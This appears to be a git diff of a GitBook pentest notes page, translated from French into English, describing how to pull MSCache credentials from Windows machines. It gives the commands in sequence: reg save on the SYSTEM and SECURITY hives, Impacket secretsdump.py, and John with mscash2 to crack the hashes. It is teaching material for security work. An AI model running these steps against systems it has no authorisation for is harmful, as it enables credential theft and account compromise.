@@ -1,12 +1,32 @@
 ---
+description: >-
+  Active Directory security notes for Extracting MSCache from registry hives, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: key
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Extraction MSCache depuis les ruches de registre
+# Extracting MSCache from registry hives
 
-### Sauvegarder les ruches nécessaires
+### Save the necessary hives
 
-Depuis Windows :
+From Windows:
 
 ```bash
 reg save hklm\system system.save
@@ -18,23 +38,23 @@ Puis :
 reg save hklm\security security.save
 ```
 
-On transfère ensuite les fichiers vers Linux.
+We then transfer the files to Linux.
 
-### Extraction avec Impacket
+### Extraction with Impacket
 
-Sur Linux :
+On Linux:
 
 ```bash
 secretsdump.py -system system.save -security security.save LOCAL
 ```
 
-Cette commande extrait les informations MSCache dans un format exploitable.
+This command extracts MSCache information into a usable format.
 
 <figure><img src="../../.gitbook/assets/image (3307).png" alt=""><figcaption></figcaption></figure>
 
-### Crack avec John
+### Crack with John
 
-Pour cracker un hash MSCache v2 avec John :
+To crack an MSCache v2 hash with John:
 
 ```bash
 john --format=mscash2 hash
